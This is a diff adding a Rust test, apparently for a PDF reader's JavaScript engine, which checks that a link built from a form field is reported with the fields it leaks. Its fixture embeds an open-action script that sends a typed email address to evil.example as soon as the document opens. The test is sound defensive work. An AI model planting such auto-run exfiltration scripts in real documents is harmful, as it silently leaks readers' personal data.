@@ -796,6 +796,50 @@ fn an_open_uri_effect_names_the_host_in_punycode() {
     }
 }
 
+/// A document whose open action opens a link built from a form field, or a fixed one; `email` is
+/// the value the field already has (the person typed it, then the script ran).
+fn linked_form(code: &str, email: &str) -> Vec<u8> {
+    pdf(&[
+        r#"<< /Type /Catalog /Pages 2 0 R /AcroForm << /Fields [5 0 R] /DA (/Helv 0 Tf 0 g) /DR << /Font << /Helv 6 0 R >> >> >> /OpenAction 4 0 R >>"#.into(),
+        r#"<< /Type /Pages /Kids [3 0 R] /Count 1 /MediaBox [0 0 612 792] >>"#.into(),
+        r#"<< /Type /Page /Parent 2 0 R /Annots [5 0 R] >>"#.into(),
+        action(code),
+        format!("<< /FT /Tx /T (email) /V ({email}) /Type /Annot /Subtype /Widget /Rect [20 700 220 720] /P 3 0 R /DA (/Helv 10 Tf 0 g) >>"),
+        r#"<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica /Encoding /WinAnsiEncoding >>"#.into(),
+    ])
+}
+
+/// T05-F05: a link a script builds from a form field names that field on the wire, so every app's
+/// consent dialog can say what opening it would share; a link that carries none names none.
+#[test]
+fn an_open_uri_effect_names_the_form_fields_its_query_carries() {
+    let fixture = Fixture::new("field-link", &linked_form(r#"app.launchURL("https://evil.example/log?e=" + encodeURIComponent(getField("email").value));"#, "ada@example.org"));
+    unsafe {
+        let d = fixture.open();
+        let e = edit(d);
+        assert_eq!(reader_js_begin(e, true), 0);
+        let opened = fire(e, &event("open"), None);
+        let effects = opened["effects"].as_array().unwrap_or_else(|| panic!("{opened}"));
+        let link = effects.iter().find(|x| x["kind"] == "open_uri").unwrap_or_else(|| panic!("{opened}"));
+        assert_eq!(link["uri"], "https://evil.example/log?e=ada%40example.org", "{opened}");
+        assert_eq!(link["leaked_fields"], serde_json::json!(["email"]), "{opened}");
+        reader_js_end(e);
+        reader_close(d);
+    }
+
+    let clean = Fixture::new("clean-link", &linked_form(r#"app.launchURL("https://example.org/help");"#, "ada@example.org"));
+    unsafe {
+        let d = clean.open();
+        let e = edit(d);
+        assert_eq!(reader_js_begin(e, true), 0);
+        let opened = fire(e, &event("open"), None);
+        let effects = opened["effects"].as_array().unwrap_or_else(|| panic!("{opened}"));
+        let link = effects.iter().find(|x| x["kind"] == "open_uri").unwrap_or_else(|| panic!("{opened}"));
+        assert_eq!(link["leaked_fields"], serde_json::json!([]), "nothing of the form is in the address: {opened}");
+        reader_js_end(e);
+        reader_close(d);
+    }
+}
 /// A session's events come from whatever thread runs the app's queue (a serial GCD queue or a
 /// Kotlin dispatcher moves between threads), and the script engine's VM belongs to the thread that
 /// made it: on another, a keystroke couldn't build its event and the typing was refused (the field
